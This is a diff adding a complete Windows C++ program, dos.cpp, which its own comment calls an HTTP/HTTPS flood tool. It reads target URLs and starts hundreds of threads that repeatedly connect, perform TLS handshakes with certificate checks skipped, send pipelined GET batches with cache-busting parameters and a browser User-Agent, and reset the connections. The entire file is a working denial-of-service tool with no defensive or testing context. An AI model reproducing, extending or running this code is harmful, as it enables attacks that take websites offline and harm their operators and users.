@@ -1,0 +1,266 @@
+// dos.cpp - HTTP/HTTPS flood: connect, TLS handshake, pipelined GETs, drop
+#define SECURITY_WIN32
+#define WIN32_LEAN_AND_MEAN
+#include <winsock2.h>
+#include <ws2tcpip.h>
+#include <windows.h>
+#include <security.h>
+#include <schannel.h>
+#include <iostream>
+#include <string>
+#include <vector>
+#include <thread>
+#include <atomic>
+#include <chrono>
+#include <cstdlib>
+#include <cctype>
+
+#pragma comment(lib, "ws2_32.lib")
+#pragma comment(lib, "secur32.lib")
+
+static std::atomic<bool> g_stop{ false };
+static std::atomic<long long> g_hits{ 0 };
+static std::atomic<long long> g_err{ 0 };
+
+struct Target {
+    bool tls = true;
+    std::string host;
+    std::string path = "/";
+    std::string sep  = "?";
+    int  port = 443;
+    sockaddr_in addr{};
+};
+
+static bool send_all(SOCKET s, const char* p, int n)
+{
+    while (n > 0) {
+        int k = send(s, p, n, 0);
+        if (k <= 0) return false;
+        p += k; n -= k;
+    }
+    return true;
+}
+
+// ---- TLS (Schannel) ----
+static bool tls_handshake(SOCKET s, const std::string& host, CredHandle& cred, CtxtHandle& ctx)
+{
+    ULONG req = ISC_REQ_SEQUENCE_DETECT | ISC_REQ_REPLAY_DETECT | ISC_REQ_CONFIDENTIALITY |
+                ISC_REQ_EXTENDED_ERROR | ISC_REQ_ALLOCATE_MEMORY | ISC_REQ_STREAM |
+                ISC_REQ_MANUAL_CRED_VALIDATION;   // skip cert checks, faster
+
+    SecBuffer out{ 0, SECBUFFER_TOKEN, nullptr };
+    SecBufferDesc outDesc{ SECBUFFER_VERSION, 1, &out };
+    DWORD flags = 0;
+
+    SECURITY_STATUS ss = InitializeSecurityContextA(&cred, nullptr, (SEC_CHAR*)host.c_str(),
+        req, 0, 0, nullptr, 0, &ctx, &outDesc, &flags, nullptr);
+    if (ss != SEC_I_CONTINUE_NEEDED) return false;
+
+    if (out.cbBuffer && !send_all(s, (char*)out.pvBuffer, (int)out.cbBuffer)) return false;
+    FreeContextBuffer(out.pvBuffer);
+
+    std::vector<char> data(32768);
+    for (;;)
+    {
+        int n = recv(s, data.data(), (int)data.size(), 0);
+        if (n <= 0) return false;
+
+        SecBuffer in[2] = { { (ULONG)n, SECBUFFER_TOKEN, data.data() },
+                            { 0, SECBUFFER_EMPTY, nullptr } };
+        SecBufferDesc inDesc{ SECBUFFER_VERSION, 2, in };
+        out = { 0, SECBUFFER_TOKEN, nullptr };
+
+        ss = InitializeSecurityContextA(&cred, &ctx, (SEC_CHAR*)host.c_str(), req, 0, 0,
+                                        &inDesc, 0, nullptr, &outDesc, &flags, nullptr);
+
+        if (out.cbBuffer) {
+            bool ok = send_all(s, (char*)out.pvBuffer, (int)out.cbBuffer);
+            FreeContextBuffer(out.pvBuffer);
+            if (!ok) return false;
+        }
+        if (ss == SEC_E_OK) return true;
+        if (ss == SEC_I_CONTINUE_NEEDED || ss == SEC_I_INCOMPLETE_CREDENTIALS) continue;
+        return false;
+    }
+}
+
+static bool tls_send(SOCKET s, CtxtHandle& ctx, const std::string& buf)
+{
+    SecPkgContext_StreamSizes sz;
+    if (QueryContextAttributesA(&ctx, SECPKG_ATTR_STREAM_SIZES, &sz) != SEC_E_OK) return false;
+
+    std::vector<char> msg(sz.cbHeader + buf.size() + sz.cbTrailer);
+    memcpy(msg.data() + sz.cbHeader, buf.data(), buf.size());
+
+    SecBuffer b[4] = {
+        { sz.cbHeader, SECBUFFER_STREAM_HEADER, msg.data() },
+        { (ULONG)buf.size(), SECBUFFER_DATA, msg.data() + sz.cbHeader },
+        { sz.cbTrailer, SECBUFFER_STREAM_TRAILER, msg.data() + sz.cbHeader + buf.size() },
+        { 0, SECBUFFER_EMPTY, nullptr }
+    };
+    SecBufferDesc d{ SECBUFFER_VERSION, 4, b };
+    if (EncryptMessage(&ctx, 0, &d, 0) != SEC_E_OK) return false;
+
+    return send_all(s, msg.data(), (int)msg.size());
+}
+
+// ---- worker ----
+static void worker(Target t, unsigned long id, int pipe)
+{
+    CredHandle cred{}; CtxtHandle ctx{};
+    bool haveCred = false;
+
+    if (t.tls) {
+        SCHANNEL_CRED sc{};
+        sc.dwVersion = SCHANNEL_CRED_VERSION;
+        sc.grbitEnabledProtocols = SP_PROT_TLS1_2_CLIENT;
+        if (AcquireCredentialsHandleA(nullptr,
+                (SEC_CHAR*)"Microsoft Unified Security Protocol Provider",
+                SECPKG_CRED_OUTBOUND, nullptr, &sc, nullptr, nullptr, &cred, nullptr) == SEC_E_OK)
+            haveCred = true;
+    }
+
+    unsigned long n = 0;
+    while (!g_stop)
+    {
+        SOCKET s = socket(AF_INET, SOCK_STREAM, IPPROTO_TCP);
+        if (s == INVALID_SOCKET) { ++g_err; continue; }
+
+        linger lg{ 1, 0 };                       // RST close, no TIME_WAIT pileup
+        setsockopt(s, SOL_SOCKET, SO_LINGER, (char*)&lg, sizeof(lg));
+        DWORD tmo = 150;                         // don't hang forever on dead hosts
+        setsockopt(s, SOL_SOCKET, SO_RCVTIMEO, (char*)&tmo, sizeof(tmo));
+
+        bool up = connect(s, (sockaddr*)&t.addr, sizeof(t.addr)) == 0;
+        if (up && t.tls) up = haveCred && tls_handshake(s, t.host, cred, ctx);
+
+        if (up)
+        {
+            // pipelined batch: many requests, one handshake
+            std::string batch;
+            batch.reserve(400 * pipe);
+            for (int i = 0; i < pipe; ++i) {
+                batch += "GET " + t.path + t.sep + "x=" + std::to_string(id) +
+                         "-" + std::to_string(++n) + " HTTP/1.1\r\n";
+                batch += "Host: " + t.host + "\r\n";
+                batch += "User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64)\r\n";
+                batch += "Accept: */*\r\nAccept-Encoding: identity\r\n";
+                batch += "Connection: keep-alive\r\n\r\n";
+            }
+            bool sent = t.tls ? tls_send(s, ctx, batch) : send_all(s, batch.data(), (int)batch.size());
+            if (sent) {
+                char tmp[4096];
+                recv(s, tmp, sizeof(tmp), 0);     // give the server a moment
+                g_hits += pipe;
+            } else g_err += pipe;
+        }
+        else ++g_err;
+
+        if (t.tls && ctx.dwLower) { DeleteSecurityContext(&ctx); ctx = CtxtHandle{}; }
+        closesocket(s);
+    }
+    if (haveCred) FreeCredentialsHandle(&cred);
+}
+
+// ---- URL parsing ----
+static bool parse_url(std::string in, Target& t)
+{
+    if (in.empty()) return false;
+    auto p = in.find("://");
+    if (p != std::string::npos) {
+        std::string sch = in.substr(0, p);
+        for (auto& c : sch) c = (char)tolower(c);
+        if (sch == "http") { t.tls = false; t.port = 80; }
+        else if (sch != "https") return false;
+        in = in.substr(p + 3);
+    }
+    auto slash = in.find('/');
+    std::string hp = (slash == std::string::npos) ? in : in.substr(0, slash);
+    if (slash != std::string::npos) t.path = in.substr(slash);
+    if (t.path.empty()) t.path = "/";
+    t.sep = (t.path.find('?') != std::string::npos) ? "&" : "?";
+
+    auto colon = hp.find(':');
+    if (colon != std::string::npos) { t.port = atoi(hp.substr(colon + 1).c_str()); hp = hp.substr(0, colon); }
+    if (hp.empty() || t.port <= 0) return false;
+    t.host = hp;
+    return true;
+}
+
+static bool resolve(Target& t)
+{
+    addrinfo hints{}, * res = nullptr;
+    hints.ai_family = AF_INET; hints.ai_socktype = SOCK_STREAM;
+    if (getaddrinfo(t.host.c_str(), std::to_string(t.port).c_str(), &hints, &res) != 0 || !res)
+        return false;
+    t.addr = *(sockaddr_in*)res->ai_addr;
+    freeaddrinfo(res);
+    return true;
+}
+
+static BOOL WINAPI on_ctrl(DWORD) { g_stop = true; return TRUE; }
+
+int main(int argc, char** argv)
+{
+    int threads = 300, seconds = 60, pipe = 10;
+    std::vector<std::string> raw;
+
+    for (int i = 1; i < argc; ++i) {
+        std::string a = argv[i];
+        if      (a == "-t" && i + 1 < argc) threads = atoi(argv[++i]);
+        else if (a == "-s" && i + 1 < argc) seconds = atoi(argv[++i]);
+        else if (a == "-p" && i + 1 < argc) pipe    = atoi(argv[++i]);
+        else raw.push_back(a);
+    }
+
+    if (raw.empty()) {
+        std::cout << "Enter URL(s), one per line, blank line to start:\n";
+        std::string line;
+        while (std::getline(std::cin, line) && !line.empty()) raw.push_back(line);
+    }
+    if (raw.empty()) { std::cout << "No target.\n"; return 1; }
+
+    std::vector<Target> targets;
+    for (auto& r : raw) {
+        Target t;
+        if (parse_url(r, t) && resolve(t)) targets.push_back(t);
+        else std::cout << "skip (bad/unresolvable): " << r << "\n";
+    }
+    if (targets.empty()) return 1;
+
+    WSADATA wsa;
+    if (WSAStartup(MAKEWORD(2, 2), &wsa) != 0) return 1;
+    for (auto& t : targets) if (!resolve(t)) { std::cout << "DNS failed: " << t.host << "\n"; return 1; }
+    SetConsoleCtrlHandler(on_ctrl, TRUE);
+
+    std::cout << "\nTargets:\n";
+    for (auto& t : targets)
+        std::cout << "  " << (t.tls ? "https://" : "http://") << t.host
+                  << ":" << t.port << t.path << "\n";
+    std::cout << "Threads: " << threads << "   Pipeline: " << pipe
+              << "   Runtime: " << seconds << "s   (Ctrl+C to stop early)\n\n";
+
+    int per = threads / (int)targets.size(); if (per < 1) per = 1;
+    std::vector<std::thread> pool;
+    unsigned long id = 0;
+    for (auto& t : targets)
+        for (int i = 0; i < per; ++i) pool.emplace_back(worker, t, id++, pipe);
+
+    auto start = std::chrono::steady_clock::now();
+    long long last = 0;
+    while (std::chrono::duration_cast<std::chrono::seconds>(
+               std::chrono::steady_clock::now() - start).count() < seconds && !g_stop)
+    {
+        std::this_thread::sleep_for(std::chrono::milliseconds(1000));
+        long long h = g_hits.load();
+        std::cout << "\rrequests: " << h << "   (" << (h - last) << "/s)   errors: "
+                  << g_err.load() << "      " << std::flush;
+        last = h;
+    }
+
+    g_stop = true;
+    for (auto& t : pool) t.join();
+    std::cout << "\n\nDone. " << g_hits.load() << " requests, " << g_err.load() << " failed.\n";
+    WSACleanup();
+    return 0;
+}
